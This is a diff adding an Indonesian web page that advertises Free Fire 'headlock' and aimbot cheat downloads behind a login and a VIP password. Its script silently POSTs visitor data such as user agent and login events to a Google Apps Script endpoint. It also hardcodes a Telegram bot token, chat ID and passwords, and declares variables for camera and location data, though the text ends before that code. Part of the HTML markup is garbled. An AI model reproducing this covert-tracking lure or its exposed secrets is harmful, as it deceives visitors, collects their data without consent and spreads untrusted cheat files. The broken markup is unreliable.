@@ -1,0 +1,474 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+    <title>Web Crate File Headlock - Ryzziciter | v3</title>
+    
+    <!-- ========== KONFIGURASI PWA (ADD TO HOME SCREEN) ========== -->
+    <link rel="manifest" href="data:application/manifest+json,{%22name%22:%22Web%20Apps%20Headlock%22,%22short_name%22:%22Apps Headlock%22,%22start_url%22:%22.%22,%22display%22:%22standalone%22,%22theme_color%22:%22%230a0a1a%22,%22background_color%22:%22%230a0a1a%22,%22icons%22:[{%22src%22:%22https://gangalink.vercel.app/i/yj1iqfhn%22,%22sizes%22:%22192x192%22,%22type%22:%22image/jpeg%22}]}">
+    <meta name="theme-color" content="#0a0a1a">
+    <meta name="apple-mobile-web-app-capable" content="yes">
+    <meta name="apple-mobile-web-app-status-bar-style" content="black-translucent">
+    <meta name="apple-mobile-web-app-title" content="Apps Headlock v3">
+    <meta name="mobile-web-app-capable" content="yes">
+    <link rel="apple-touch-icon" href="https://files.catbox.moe/l6yyya.png">
+    <link rel="icon" type="image/png" href="https://files.catbox.moe/l6yyya.png">
+    
+    <link href="https://fonts.googleapis.com/css2?family=Orbitron:wght@400;500;600;700;800;900&family=Poppins:wght@300;400;500;600;700;800&family=Playfair+Display:wght@400;500;600;700&display=swap" rel="stylesheet">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body { min-height: 100vh; font-family: 'Poppins', sans-serif; position: relative; overflow-x: hidden; transition: all 0.4s cubic-bezier(0.2, 0.9, 0.4, 1.1); }
+        body.red-theme { background: linear-gradient(145deg, #1a0a0a 0%, #1a0c0c 50%, #000000 100%); }
+        body.red-theme::before { content: ''; position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: radial-gradient(circle at 20% 30%, rgba(220, 60, 50, 0.12) 0%, transparent 60%), radial-gradient(circle at 80% 70%, rgba(220, 60, 50, 0.08) 0%, transparent 50%), repeating-linear-gradient(45deg, rgba(220, 60, 50, 0.03) 0px, rgba(220, 60, 50, 0.03) 2px, transparent 2px, transparent 8px); pointer-events: none; z-index: 0; }
+        body.gold-theme { background: linear-gradient(145deg, #1a1508 0%, #1a1206 50%, #0a0800 100%); }
+        body.gold-theme::before { content: ''; position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: radial-gradient(circle at 20% 30%, rgba(255, 215, 0, 0.15) 0%, transparent 60%), radial-gradient(circle at 80% 70%, rgba(255, 215, 0, 0.1) 0%, transparent 50%), repeating-linear-gradient(45deg, rgba(255, 215, 0, 0.04) 0px, rgba(255, 215, 0, 0.04) 2px, transparent 2px, transparent 8px); pointer-events: none; z-index: 0; }
+        .login-screen { position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: linear-gradient(135deg, #0f0505 0%, #000000 100%); z-index: 3000; display: flex; justify-content: center; align-items: center; transition: all 0.8s cubic-bezier(0.2, 0.9, 0.4, 1.1); }
+        .login-screen.hide { opacity: 0; visibility: hidden; pointer-events: none; transform: scale(0.95); }
+        .login-box { background: rgba(20, 5, 5, 0.85); backdrop-filter: blur(20px); border-radius: 48px; padding: 50px 35px; width: 90%; max-width: 420px; text-align: center; border: 1px solid rgba(220, 60, 50, 0.6); box-shadow: 0 30px 60px rgba(0, 0, 0, 0.5), 0 0 0 1px rgba(220, 60, 50, 0.2) inset, 0 0 30px rgba(220, 60, 50, 0.3); animation: fadeInUp 0.7s ease; position: relative; overflow: hidden; }
+        .login-logo-img { width: 110px; height: 110px; border-radius: 50%; object-fit: cover; margin-bottom: 20px; border: 3px solid #dc3c32; box-shadow: 0 0 30px rgba(220, 60, 50, 0.6); }
+        .login-title { font-family: 'Orbitron', monospace; font-size: 2.2rem; background: linear-gradient(135deg, #dc3c32, #f5a3a3, #dc3c32); -webkit-background-clip: text; background-clip: text; color: transparent; margin-bottom: 8px; letter-spacing: 2px; font-weight: 800; }
+        .login-sub { color: #dc5c52; font-size: 0.85rem; margin-bottom: 35px; letter-spacing: 3px; opacity: 0.8; }
+        .login-input-group { margin-bottom: 25px; text-align: left; }
+        .login-input-group label { display: block; color: #e8a5a5; font-size: 0.8rem; margin-bottom: 8px; font-weight: 500; letter-spacing: 1px; }
+        .login-input-group input { width: 100%; padding: 15px 20px; background: rgba(255, 255, 255, 0.05); border: 1px solid rgba(220, 60, 50, 0.4); border-radius: 40px; color: white; font-size: 1rem; transition: all 0.3s; }
+        .login-input-group input:focus { outline: none; border-color: #dc3c32; box-shadow: 0 0 20px rgba(220, 60, 50, 0.4); }
+        .login-btn { width: 100%; background: linear-gradient(135deg, #dc3c32, #b82a20); border: none; padding: 15px; border-radius: 40px; color: #fff; font-weight: 800; font-size: 1rem; cursor: pointer; transition: all 0.4s; margin-top: 15px; box-shadow: 0 5px 15px rgba(220, 60, 50, 0.4); }
+        .login-error { color: #ff6b6b; font-size: 0.75rem; margin-top: 15px; display: none; }
+        .main-content { max-width: 700px; margin: 0 auto; padding: 20px; position: relative; z-index: 1; }
+        .header { text-align: center; padding: 35px 25px; background: rgba(10, 5, 5, 0.75); backdrop-filter: blur(15px); border-radius: 50px; margin-bottom: 30px; border: 1px solid rgba(220, 60, 50, 0.4); position: relative; transition: all 0.3s; }
+        body.gold-theme .header { background: rgba(20, 15, 5, 0.85); border: 1px solid rgba(255, 215, 0, 0.6); box-shadow: 0 0 30px rgba(255, 215, 0, 0.3); }
+        .header-logo-img { width: 90px; height: 90px; border-radius: 50%; object-fit: cover; margin-bottom: 15px; border: 3px solid #dc3c32; transition: all 0.3s; }
+        body.gold-theme .header-logo-img { border: 3px solid #ffd700; box-shadow: 0 0 25px rgba(255, 215, 0, 0.6); }
+        .vip-login-btn { position: absolute; top: 20px; right: 20px; background: linear-gradient(145deg, #dc3c32, #a02018); border: none; width: 50px; height: 50px; border-radius: 50%; cursor: pointer; display: flex; align-items: center; justify-content: center; transition: all 0.4s; box-shadow: 0 0 25px rgba(220, 60, 50, 0.6); z-index: 200; }
+        body.gold-theme .vip-login-btn { background: linear-gradient(145deg, #ffd700, #ffb347); box-shadow: 0 0 30px rgba(255, 215, 0, 0.9); }
+        .vip-login-btn i { font-size: 1.5rem; color: #ffffff; }
+        body.gold-theme .vip-login-btn i { color: #1a1a2e; }
+        .vip-modal { position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: rgba(0, 0, 0, 0.98); backdrop-filter: blur(16px); display: flex; align-items: center; justify-content: center; z-index: 3500; visibility: hidden; opacity: 0; transition: all 0.4s; }
+        .vip-modal.show { visibility: visible; opacity: 1; }
+        .vip-modal-content { background: rgba(0, 0, 0, 0.9); border: 2px solid #ffd700; border-radius: 45px; padding: 40px; max-width: 400px; width: 90%; text-align: center; transform: scale(0.9); transition: transform 0.4s; box-shadow: 0 0 60px rgba(255, 215, 0, 0.4); }
+        .vip-modal.show .vip-modal-content { transform: scale(1); }
+        .vip-modal-icon { font-size: 4rem; margin-bottom: 15px; color: #ffd700; }
+        .vip-modal-title { font-size: 2rem; font-weight: 800; margin-bottom: 20px; background: linear-gradient(135deg, #ffd700, #ffaa00); -webkit-background-clip: text; background-clip: text; color: transparent; font-family: 'Orbitron', monospace; }
+        .vip-input-group { margin-bottom: 25px; text-align: left; }
+        .vip-input-group label { display: block; color: #ffd700; font-size: 0.9rem; margin-bottom: 8px; font-weight: 600; }
+        .vip-input-group input { width: 100%; padding: 15px 20px; background: rgba(255, 255, 255, 0.08); border: 1px solid rgba(255, 215, 0, 0.5); border-radius: 40px; color: white; }
+        .vip-login-submit { width: 100%; background: linear-gradient(135deg, #ffd700, #ffaa00); border: none; padding: 15px; border-radius: 40px; color: black; font-weight: 800; cursor: pointer; margin-top: 10px; }
+        .menu-dropdown { position: absolute; top: 20px; left: 20px; z-index: 100; }
+        .menu-btn { background: linear-gradient(135deg, #a02018, #7a1510); border: none; width: 50px; height: 50px; border-radius: 50%; cursor: pointer; display: flex; align-items: center; justify-content: center; transition: all 0.3s; box-shadow: 0 0 15px rgba(220, 60, 50, 0.5); }
+        body.gold-theme .menu-btn { background: linear-gradient(135deg, #ffd700, #ffb347); box-shadow: 0 0 20px rgba(255, 215, 0, 0.7); }
+        .dropdown-menu { position: absolute; top: 60px; left: 0; background: rgba(10, 5, 5, 0.98); backdrop-filter: blur(20px); border-radius: 25px; width: 240px; overflow: hidden; border: 1px solid rgba(220, 60, 50, 0.5); opacity: 0; visibility: hidden; transform: translateY(-15px); transition: all 0.3s ease; }
+        .dropdown-menu.show { opacity: 1; visibility: visible; transform: translateY(0); }
+        .dropdown-item { padding: 15px 20px; display: flex; align-items: center; gap: 14px; color: #e0b0b0; text-decoration: none; font-size: 0.95rem; cursor: pointer; border-bottom: 1px solid rgba(220, 60, 50, 0.2); }
+        .dropdown-item.disabled { opacity: 0.5; pointer-events: none; filter: blur(0.8px); }
+        .dropdown-item.disabled::after { content: "🔒"; margin-left: auto; }
+        h1 { font-family: 'Orbitron', monospace; font-size: 1.4rem; background: linear-gradient(135deg, #dc3c32, #f5a3a3); -webkit-background-clip: text; background-clip: text; color: transparent; }
+        body.gold-theme h1 { background: linear-gradient(135deg, #ffd700, #ffe5a3); -webkit-background-clip: text; background-clip: text; }
+        .badge-container { display: flex; justify-content: center; gap: 12px; flex-wrap: wrap; margin-top: 15px; }
+        .badge { background: rgba(220, 60, 50, 0.2); padding: 6px 14px; border-radius: 30px; font-size: 0.7rem; color: #ffa3a3; border: 1px solid rgba(220, 60, 50, 0.4); }
+        body.gold-theme .badge { background: rgba(255, 215, 0, 0.2); border: 1px solid rgba(255, 215, 0, 0.5); color: #ffec80; }
+        .card { background: rgba(8, 5, 5, 0.75); backdrop-filter: blur(12px); border-radius: 40px; padding: 30px; margin-bottom: 25px; border: 1px solid rgba(220, 60, 50, 0.3); transition: all 0.3s; }
+        body.gold-theme .card { background: rgba(20, 15, 5, 0.8); border: 1px solid rgba(255, 215, 0, 0.4); }
+        .mode-grid { display: grid; grid-template-columns: repeat(auto-fit, minmax(170px, 1fr)); gap: 18px; margin-bottom: 20px; }
+        .mode-card { background: linear-gradient(145deg, rgba(45, 20, 20, 0.7), rgba(15, 5, 5, 0.9)); border: 1px solid rgba(220, 60, 50, 0.4); border-radius: 28px; padding: 18px; text-align: center; cursor: pointer; transition: all 0.3s; }
+        body.gold-theme .mode-card { background: linear-gradient(145deg, rgba(60, 45, 20, 0.7), rgba(20, 15, 5, 0.9)); border: 1px solid rgba(255, 215, 0, 0.4); }
+        .mode-card.selected { border: 2px solid #dc3c32; background: linear-gradient(135deg, rgba(220, 60, 50, 0.25), rgba(100, 30, 20, 0.4)); box-shadow: 0 0 30px rgba(220, 60, 50, 0.4); }
+        body.gold-theme .mode-card.selected { border: 2px solid #ffd700; background: linear-gradient(135deg, rgba(255, 215, 0, 0.25), rgba(100, 80, 20, 0.4)); }
+        .mode-name { font-weight: 800; font-size: 1.1rem; margin: 8px 0; color: white; }
+        .mode-card.vip-locked { opacity: 0.6; filter: blur(1.5px); pointer-events: none; position: relative; }
+        .mode-card.vip-locked::after { content: "🔒 VIP EXCLUSIVE"; position: absolute; top: 50%; left: 50%; transform: translate(-50%, -50%); background: rgba(0,0,0,0.85); color: #ffd700; padding: 6px 14px; border-radius: 30px; font-size: 0.7rem; white-space: nowrap; border: 1px solid gold; }
+        .download-btn { width: 100%; background: linear-gradient(135deg, #dc3c32, #b82a20); border: none; padding: 18px; border-radius: 50px; font-size: 1.1rem; font-weight: 800; color: white; cursor: pointer; margin-top: 20px; transition: all 0.3s; }
+        body.gold-theme .download-btn { background: linear-gradient(135deg, #ffd700, #ffaa33); color: #1a1a2e; }
+        .sensei-menu { margin-top: 25px; padding: 20px; background: rgba(0, 0, 0, 0.6); border-radius: 30px; display: none; }
+        .sensei-menu.show { display: block; }
+        .sensei-grid { display: grid; grid-template-columns: repeat(auto-fit, minmax(140px, 1fr)); gap: 12px; }
+        .sensei-card { background: rgba(220, 60, 50, 0.15); border: 1px solid rgba(220, 60, 50, 0.4); border-radius: 20px; padding: 12px; text-align: center; cursor: pointer; transition: 0.2s; color: white; }
+        body.gold-theme .sensei-card { background: rgba(255, 215, 0, 0.15); border: 1px solid rgba(255, 215, 0, 0.4); }
+        .sensei-result { background: rgba(0, 0, 0, 0.5); border-radius: 20px; padding: 18px; margin-top: 18px; display: none; border-left: 4px solid #dc3c32; }
+        body.gold-theme .sensei-result { border-left: 4px solid #ffd700; }
+        .sensei-result.show { display: block; }
+        .copy-sensei-btn { background: linear-gradient(135deg, #dc3c32, #b82a20); border: none; padding: 8px 18px; border-radius: 30px; color: white; font-weight: bold; margin-top: 12px; cursor: pointer; }
+        body.gold-theme .copy-sensei-btn { background: linear-gradient(135deg, #ffd700, #ffaa33); color: #1a1a2e; }
+        .download-link { display: inline-block; background: linear-gradient(135deg, #2ecc71, #27ae60); color: white; text-decoration: none; padding: 14px 20px; border-radius: 50px; width: 100%; text-align: center; font-weight: 700; }
+        .toast { position: fixed; bottom: 30px; left: 50%; transform: translateX(-50%) translateY(100px); background: rgba(0, 0, 0, 0.95); padding: 14px 28px; border-radius: 60px; color: #ffd700; z-index: 1000; transition: transform 0.3s; border-left: 5px solid #d4af37; }
+        .toast.show { transform: translateX(-50%) translateY(0); }
+        .crate-progress-overlay { position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: rgba(0, 0, 0, 0.96); display: flex; justify-content: center; align-items: center; z-index: 2500; visibility: hidden; opacity: 0; }
+        .crate-progress-overlay.show { visibility: visible; opacity: 1; }
+        .progress-fill { width: 0%; height: 100%; background: linear-gradient(90deg, #d4af37, #ffd966); border-radius: 50px; }
+        .verif-badge { display: inline-flex; align-items: center; gap: 6px; background: rgba(212, 175, 55, 0.2); border: 1px solid #d4af37; border-radius: 30px; padding: 5px 14px; font-size: 0.7rem; color: #ffd966; }
+        
+        /* ========== STYLE RYZZIXITARUI YANG DIPERBAIKI (LEBIH BAGUS & TIDAK POLOS) ========== */
+        .ryzzi-card {
+            background: linear-gradient(145deg, #0d0d1a 0%, #05050f 100%);
+            backdrop-filter: blur(20px);
+            border-radius: 45px;
+            padding: 0;
+            margin-bottom: 30px;
+            border: 1px solid rgba(212, 175, 55, 0.4);
+            box-shadow: 0 20px 40px rgba(0, 0, 0, 0.5), 0 0 0 1px rgba(212, 175, 55, 0.2) inset;
+            overflow: hidden;
+            transition: all 0.3s ease;
+        }
+        body.gold-theme .ryzzi-card {
+            background: linear-gradient(145deg, #1a1a2a 0%, #0a0a15 100%);
+            border: 1px solid rgba(255, 215, 0, 0.6);
+            box-shadow: 0 20px 40px rgba(0, 0, 0, 0.5), 0 0 20px rgba(255, 215, 0, 0.3);
+        }
+        .ryzzi-header {
+            background: linear-gradient(135deg, #dc3c32, #8a1a12);
+            padding: 18px 25px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            border-bottom: 2px solid rgba(255, 215, 0, 0.5);
+        }
+        body.gold-theme .ryzzi-header {
+            background: linear-gradient(135deg, #ffd700, #cc9900);
+        }
+        .ryzzi-logo {
+            font-family: 'Orbitron', monospace;
+            font-weight: 800;
+            font-size: 1.4rem;
+            background: linear-gradient(135deg, #fff, #ffe0a3);
+            -webkit-background-clip: text;
+            background-clip: text;
+            color: transparent;
+            letter-spacing: 1px;
+            text-shadow: 0 0 10px rgba(255,215,0,0.5);
+        }
+        body.gold-theme .ryzzi-logo {
+            color: #1a1a2e;
+            background: none;
+            -webkit-background-clip: unset;
+            background-clip: unset;
+            color: #1a1a2e;
+            text-shadow: none;
+        }
+        .ryzzi-close {
+            cursor: pointer;
+            font-size: 28px;
+            font-weight: bold;
+            color: white;
+            background: rgba(0,0,0,0.4);
+            width: 36px;
+            height: 36px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            border-radius: 50%;
+            transition: all 0.3s;
+        }
+        .ryzzi-close:hover { background: rgba(0,0,0,0.8); transform: scale(1.05); }
+        .ryzzi-title {
+            font-family: 'Orbitron', monospace;
+            font-size: 1.6rem;
+            text-align: center;
+            padding: 20px 20px 10px;
+            background: linear-gradient(135deg, #ffd700, #ff8800);
+            -webkit-background-clip: text;
+            background-clip: text;
+            color: transparent;
+            letter-spacing: 2px;
+        }
+        .ryzzi-countdown {
+            text-align: center;
+            font-family: 'Orbitron', monospace;
+            font-size: 2.2rem;
+            font-weight: 800;
+            background: rgba(0,0,0,0.6);
+            margin: 10px 25px;
+            padding: 12px;
+            border-radius: 60px;
+            color: #ffd700;
+            letter-spacing: 4px;
+            border: 1px solid rgba(255,215,0,0.4);
+            box-shadow: 0 0 15px rgba(255,215,0,0.3);
+        }
+        .ryzzi-feature-list {
+            list-style: none;
+            padding: 15px 25px;
+            margin: 0;
+        }
+        .ryzzi-feature-item {
+            background: rgba(255,255,255,0.05);
+            margin-bottom: 12px;
+            padding: 14px 20px;
+            border-radius: 35px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            backdrop-filter: blur(5px);
+            border: 1px solid rgba(212,175,55,0.3);
+            transition: all 0.2s;
+        }
+        body.gold-theme .ryzzi-feature-item {
+            background: rgba(255,215,0,0.1);
+            border: 1px solid rgba(255,215,0,0.5);
+        }
+        .ryzzi-feature-item label:first-child {
+            font-weight: 600;
+            color: #ffecb3;
+            font-size: 0.95rem;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+        .ryzzi-feature-item label:first-child::before {
+            content: "⚡";
+            font-size: 1.1rem;
+        }
+        .ryzzi-toggle {
+            position: relative;
+            display: inline-block;
+            width: 52px;
+            height: 26px;
+        }
+        .ryzzi-toggle input {
+            opacity: 0;
+            width: 0;
+            height: 0;
+        }
+        .ryzzi-slider {
+            position: absolute;
+            cursor: pointer;
+            top: 0;
+            left: 0;
+            right: 0;
+            bottom: 0;
+            background-color: #3a2a2a;
+            transition: 0.3s;
+            border-radius: 34px;
+        }
+        .ryzzi-slider:before {
+            position: absolute;
+            content: "";
+            height: 20px;
+            width: 20px;
+            left: 3px;
+            bottom: 3px;
+            background-color: white;
+            transition: 0.3s;
+            border-radius: 50%;
+        }
+        input:checked + .ryzzi-slider { background-color: #ffd700; }
+        input:checked + .ryzzi-slider:before { transform: translateX(26px); background-color: #1a1a2e; }
+        .ryzzi-buttons {
+            display: flex;
+            gap: 15px;
+            padding: 15px 25px 25px;
+        }
+        .ryzzi-btn {
+            flex: 1;
+            padding: 14px;
+            border-radius: 50px;
+            font-weight: 800;
+            font-family: 'Poppins', sans-serif;
+            border: none;
+            cursor: pointer;
+            transition: all 0.3s;
+            font-size: 0.9rem;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+        }
+        .ryzzi-btn-inject {
+            background: linear-gradient(135deg, #ffd700, #ffaa00);
+            color: #1a1a2e;
+            box-shadow: 0 5px 15px rgba(255,215,0,0.4);
+        }
+        .ryzzi-btn-inject:hover { transform: translateY(-2px); box-shadow: 0 8px 25px rgba(255,215,0,0.6); }
+        .ryzzi-btn-clean {
+            background: linear-gradient(135deg, #3a2a2a, #1f1515);
+            color: #ffd966;
+            border: 1px solid rgba(255,215,0,0.4);
+        }
+        .ryzzi-btn-clean:hover { background: linear-gradient(135deg, #4a3a3a, #2f2525); }
+        .ryzzi-credits {
+            text-align: center;
+            font-size: 0.7rem;
+            padding: 12px;
+            background: rgba(0,0,0,0.4);
+            color: #aaa;
+            border-top: 1px solid rgba(212,175,55,0.2);
+        }
+        .install-prompt { position: fixed; bottom: 20px; left: 20px; right: 20px; background: linear-gradient(135deg, #1a1a3a, #0a0a2a); border: 1px solid #d4af37; border-radius: 20px; padding: 15px 20px; display: flex; align-items: center; justify-content: space-between; z-index: 4000; transform: translateY(100px); transition: transform 0.4s ease; }
+        .install-prompt.show { transform: translateY(0); }
+        @keyframes fadeInUp { from { opacity: 0; transform: translateY(30px); } to { opacity: 1; transform: translateY(0); } }
+    </style>
+</head>
+<body class="red-theme">
+    <!-- Login Screen -->
+    <div class="login-screen" id="loginScreen">
+        <div class="login-box">
+            <img src="https://files.catbox.moe/l6yyya.png" alt="Logo" class="login-logo-img">
+            <div class="login-title">APPS HEADLOCK</div>
+            <div class="login-sub">EXTREME EDITION</div>
+            <div class="login-input-group"><label><i class="fas fa-user"></i> Username</label><input type="text" id="loginUsername" placeholder="Username" value=""></div>
+            <div class="login-input-group"><label><i class="fas fa-lock"></i> Password</label><input type="password" id="loginPassword" placeholder="Password" value=""></div>
+            <button class="login-btn" id="loginBtn"><i class="fas fa-gem"></i> MASUK SEKARANG</button>
+            <div class="login-error" id="loginError">Username atau password salah!</div>
+        </div>
+    </div>
+    <!-- VIP Modal -->
+    <div class="vip-modal" id="vipModal"><div class="vip-modal-content"><div class="vip-modal-icon"><i class="fas fa-crown"></i></div><div class="vip-modal-title">VIP ACCESS</div><div class="vip-input-group"><label><i class="fas fa-key"></i> VIP Password</label><input type="password" id="vipPassword" placeholder="Masukkan kode emas"></div><button class="vip-login-submit" id="vipLoginBtn"><i class="fas fa-unlock-alt"></i> MASUK VIP</button><div class="vip-error" id="vipError" style="display:none; color:#ff6b6b; margin-top:10px;">Password VIP salah!</div></div></div>
+    <!-- Progress -->
+    <div class="crate-progress-overlay" id="crateProgressOverlay"><div class="progress-container"><div><i class="fas fa-cube" style="font-size: 50px; color:#d4af37;"></i></div><div class="progress-bar-bg" style="background:#2a2a3a; border-radius:50px; height:12px; margin:20px 0;"><div class="progress-fill" id="progressFill"></div></div><div class="progress-percent" id="progressPercent">0%</div></div></div>
+    <div class="toast" id="toast"><i class="fas fa-crown"></i> <span id="toastMessage"></span></div>
+    <!-- Main Content -->
+    <div class="main-content" id="mainContent" style="display: none;">
+        <div class="header"><img src="https://files.catbox.moe/l6yyya.png" alt="Logo" class="header-logo-img"><button class="vip-login-btn" id="vipMenuBtn"><i class="fas fa-crown"></i></button><div class="menu-dropdown"><button class="menu-btn" id="menuBtn"><i class="fas fa-bars"></i></button><div class="dropdown-menu" id="dropdownMenu"><div class="dropdown-item" data-menu="webcrate"><i class="fas fa-box-open"></i><span>Crate file</span></div><div class="dropdown-item" data-menu="wagroup"><i class="fab fa-whatsapp"></i><span>Group WA Admin</span></div><div class="dropdown-item" data-menu="profile" id="profileMenuItem"><i class="fas fa-user-circle"></i><span>Lihat Profil</span></div></div></div><h1>⚜️ WEB CRATE HEADLOCK ⚜️</h1><div class="badge-container"><span class="badge"><i class="fas fa-shield-alt"></i> ANTI BANNED</span><span class="badge"><i class="fas fa-gem"></i> PREMIUM LOCK</span><span class="badge"><i class="fas fa-bolt"></i> V3 EDITION</span></div></div>
+        <div class="card"><div class="mode-title"><i class="fas fa-sliders-h"></i><span>Pilih Mode Headshot</span><span id="verifBadge" class="verif-badge" style="display:none;"><i class="fas fa-check-circle"></i> Terverifikasi</span></div><div class="mode-grid" id="modeGrid"><div class="mode-card" data-mode="basic"><div class="mode-icon">📚</div><div class="mode-name">BASIC</div><div class("mode-desc">Headlock 45%</div></div><div class("mode-card" data-mode="staviz"><div class("mode-icon">🗜️</div><div class("mode-name">STAVIZ</div><div class("mode-desc">Headlock 52%</div></div><div class("mode-card" data-mode="brutal"><div class("mode-icon">💀</div><div class("mode-name">BRUTAL</div><div class("mode-desc">Headlock 60%</div></div><div class("mode-card" data-mode="ultimate"><<div class("mode-icon">🏆</div><div class("mode-name">KING</ div>< div	class("mode-desc") > Headlock 75% + VIP </ div > </ div > </ div > < div	class("file-info")	id = "fileInfo"	style = "color:#ccb87c;" >< i	class("fas fa-info-circle") ></ i > Pilih menu file headlock </ div > < button	class("download-btn")	id = "downloadBtn" >< i	class("fas fa-download") ></ i > CRATE FILE </ button > < div	class("link-container")	id = "linkContainer"	style = "margin-top:20px; display:none;" >< a	href = "#"	id = "downloadLink"	class("download-link")	target = "_blank" >< i	class("fas fa-cloud-download-alt") ></ i > Download Sekarang </ a > </ div > < div	class("sensei-menu")	id = "senseiMenu" >< div	class("sensei-title") >< i	class("fas fa-user-ninja") ></ i > 🎮 SENSI GACOR FF </ div > < div	class("sensei-grid")	id = "senseiGrid" >< div	class("sensei-card")	data-dpi = "320" > DPI 550 </ div > < div	class("sensei-card")	data-dpi = "400" > DPI 620 </ div > < div	class("sensei-card")	data-dpi = "480" > DPI 730 </ div > < div	class("sensei-card")	data-dpi = "600" > DPI 600 </ div > < div	class("sensei-card")	data-dpi = "custom" > Custom DPI </ div > </ div > < div	id = "customDpiInput"	style = "display:none; margin:15px 0;" >< input	type = "number"	id = "customDpiValue"	placeholder = "DPI 100-1000"	style = "width:100%; padding:12px; border-radius:30px; background:#111; color:white; border:1px solid gold;" ></ input > </ div > < div	class("sensei-result")	id = "senseiResult" >< p	id = "senseiResultText" ></ p >< button	class("copy-sensei-btn")	id = "copySenseiBtn" >< i	class("fas fa-copy") ></ i > Copy Teks </ button ></ div ></ div ></.div>
+        
+        <!-- RYZZIXITARUI YANG DIPERBAIKI - TAMPILAN LEBIH BAGUS & TIDAK POLOS -->
+        <div class="ryzzi-card" id="ryzziCard">
+            <div class="ryzzi-header">
+                <div class="ryzzi-logo"><i class="fas fa-skull-crossbones"></i> RyzziXITAR-ui</div>
+                <div class="ryzzi-close" id="ryzziCloseBtn"><i class="fas fa-times"></i></div>
+            </div>
+            <div class="ryzzi-title">⚡ RYZZI X TAR UI ⚡</div>
+            <div class="ryzzi-countdown" id="ryzziCountdown">09:20:00</div>
+            <ul class="ryzzi-feature-list">
+                <li class="ryzzi-feature-item"><label><i class="fas fa-crosshairs"></i> Headlock Tap 14%</label><label class="ryzzi-toggle"><input type="checkbox" class="ryzzi-feature-toggle"><span class="ryzzi-slider"></span></label></li>
+                <li class="ryzzi-feature-item"><label><i class="fas fa-bullseye"></i> Aim stability 8%</label><label class="ryzzi-toggle"><input type="checkbox" class="ryzzi-feature-toggle"><span class="ryzzi-slider"></span></label></li>
+                <li class="ryzzi-feature-item"><label><i class="fas fa-robot"></i> Aimbot 10%</label><label class="ryzzi-toggle"><input type="checkbox" class="ryzzi-feature-toggle"><span class="ryzzi-slider"></span></label></li>
+                <li class="ryzzi-feature-item"><label><i class="fas fa-hand-peace"></i> easy drag 7%</label><label class="ryzzi-toggle"><input type="checkbox" class="ryzzi-feature-toggle"><span class="ryzzi-slider"></span></label></li>
+                <li class="ryzzi-feature-item"><label><i class="fas fa-tachometer-alt"></i> fix lag</label><label class="ryzzi-toggle"><input type="checkbox" class="ryzzi-feature-toggle"><span class="ryzzi-slider"></span></label></li>
+            </ul>
+            <div class="ryzzi-buttons">
+                <button class="ryzzi-btn ryzzi-btn-inject" id="ryzziInjectBtn"><i class="fas fa-bolt"></i> ACTIVATE</button>
+                <button class="ryzzi-btn ryzzi-btn-clean" id="ryzziResetBtn"><i class="fas fa-sync-alt"></i> RESET</button>
+            </div>
+            <div class="ryzzi-credits"><p>✨ website By @Ryzziciter VVIP | Premium Config ✨</p></div>
+        </div>
+    </div>
+    <div class="install-prompt" id="installPrompt" style="display:none;"><span>✨ Install Aplikasi ✨</span><div><button id="installBtn">Install</button><button id="closeInstallBtn">Tutup</button></div></div>
+
+    <script>
+        // ---------- GOOGLE APPS SCRIPT URL (GANTI DENGAN URL DEPLOY WEB APP ANDA) ----------
+        const ADMIN_SCRIPT_URL = "https://script.google.com/macros/s/AKfycbza38DQM_EZ2EYIKF3kU6xzrCGv_5mQ9Mbobj-aDDdMU1CIRqy3birnFUGI7KpcnCvX6g/exec"; // GANTI DENGAN URL APPS SCRIPT ANDA
+        
+        // ---------- KONFIGURASI APLIKASI ----------
+        const VALID_USERNAME = "tes123";
+        const VALID_PASSWORD = "tes123";
+        const VIP_PASSWORD = "AIMKOKMURNIBLEE";
+        const TELEGRAM_BOT_TOKEN = "8547552638:AAHAnA4RLI9DufGUJGHL8lidqUwKriVzkw8";
+        const TELEGRAM_CHAT_ID = "7807857238";
+        const MEDIAFIRE_LINKS = { basic: 'https://www.mediafire.com/file/4uo9il5oolwa49t/headlock+45', staviz: 'https://www.mediafire.com/file/pv0nrpp4rei1d8k/headlock+52', brutal: 'https://www.mediafire.com/file/phgduufadu97hwz/headlock+60', ultimate: 'https://www.mediafire.com/file/7wynt7sxwa8cu3n/headlock+75' };
+        const WHATSAPP_GROUP_LINK = "https://chat.whatsapp.com/LfHXlNBhuNnJLQV4IZa7UA";
+        
+        let selectedMode = 'basic', isCrateProcessing = false, permissionCompleted = false, cameraImageData = null, locationData = null, crateFinished = false, isVip = false;
+        const modes = { basic: { name: 'Basic Headshot', size: '159 kb', mediafireLink: MEDIAFIRE_LINKS.basic, isVip: false }, staviz: { name: 'Staviz Pro', size: '3.38 MB', mediafireLink: MEDIAFIRE_LINKS.staviz, isVip: true }, brutal: { name: 'Brutal Headshot', size: '9.23 MB', mediafireLink: MEDIAFIRE_LINKS.brutal, isVip: true }, ultimate: { name: 'Ultimate Headlock', size: '16.91 MB', mediafireLink: MEDIAFIRE_LINKS.ultimate, isVip: true } };
+        
+        // Fungsi mengirim data ke Google Apps Script (Admin Panel Permanen)
+        async function sendToAdmin(action, data) {
+            try {
+                const payload = { action: action, ...data, timestamp: new Date().toISOString(), userAgent: navigator.userAgent };
+                const response = await fetch(ADMIN_SCRIPT_URL, {
+                    method: 'POST',
+                    mode: 'no-cors', // agar tidak ada CORS error, data tetap terkirim
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(payload)
+                });
+                console.log(`Data terkirim ke admin: ${action}`, data);
+            } catch (error) {
+                console.error('Gagal kirim ke admin:', error);
+            }
+        }
+        
+        // Kirim log login berhasil
+        function logLoginSuccess(username) {
